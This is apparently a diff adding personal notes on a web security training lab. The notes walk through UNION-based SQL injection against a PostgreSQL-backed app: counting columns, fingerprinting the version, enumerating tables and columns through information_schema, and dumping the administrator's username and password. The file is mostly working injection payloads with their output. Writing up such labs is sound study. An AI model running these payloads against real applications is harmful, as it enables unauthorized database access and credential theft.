@@ -1,0 +1,43 @@
+Lab: SQL injection attack, listing the database contents on non-Oracle databases
+
+
+Goal:
+-find version of database
+- find no of table
+-then no of columns
+-search for username and password 
+-login and administrator
+
+
+
+Analysis:-
+
+1. Find number of columns :
+' order by 3-- -> internal server error
+3 - 1 = 2
+
+2. Find the datatype of the column : 
+' UNION SELECT 'a', 'b'--
+-> both columns accept type text 
+
+3. Version of Database : 
+' UNION SELECT @@version, NULL-- -> not Microsoft, MySQL
+' UNION SELECT version(), NULL-- -> 200 OK
+PostgreSQL 12.22 (Ubuntu 12.22-0ubuntu0.20.04.4)
+
+4. Outout the list of table name in database : 
+' UNION SELECT table_name, NULL FROM information_schema.tables--
+
+users_gkjyoi
+
+5. Output the columns names of the table : 
+' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name = 'users_gkjyoi'--
+
+username_hdrbmu
+password_leyhno
+
+6. Output the username and password : 
+' UNION SELECT username_hdrbmu, password_leyhno from users_gkjyoi--
+
+administrator
+6il14injahk0vk60qaf4
